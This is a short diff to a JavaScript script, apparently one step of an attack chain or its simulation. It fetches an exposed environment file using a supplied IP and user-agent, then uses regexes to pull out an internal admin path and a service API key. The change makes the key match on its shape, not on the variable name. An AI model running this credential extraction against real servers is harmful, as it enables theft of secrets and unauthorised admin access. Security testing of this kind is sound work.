@@ -92,8 +92,8 @@ async function main() {
 
   await sleep(250);
   const envRes = await req(envPath, { ip: agentIp, ua: agentUa });
-  const adminPath = envRes.text.match(/INTERNAL_ADMIN_PATH=([^\r\n]+)/)?.[1]?.trim();
-  const apiKey = envRes.text.match(/INTERNAL_SERVICE_API_KEY=([^\r\n]+)/)?.[1]?.trim();
+  const adminPath = envRes.text.match(/=(\/[^\r\n]+\/overview)/)?.[1]?.trim();
+  const apiKey = envRes.text.match(/=([a-z0-9_-]+_[0-9a-f]{24})/i)?.[1]?.trim();
   console.log(
     `   [Step 2] Fetched ${envPath} (${envRes.elapsedMs}ms) -> extracted path=${adminPath} & key=${apiKey?.slice(0, 14)}...`,
   );
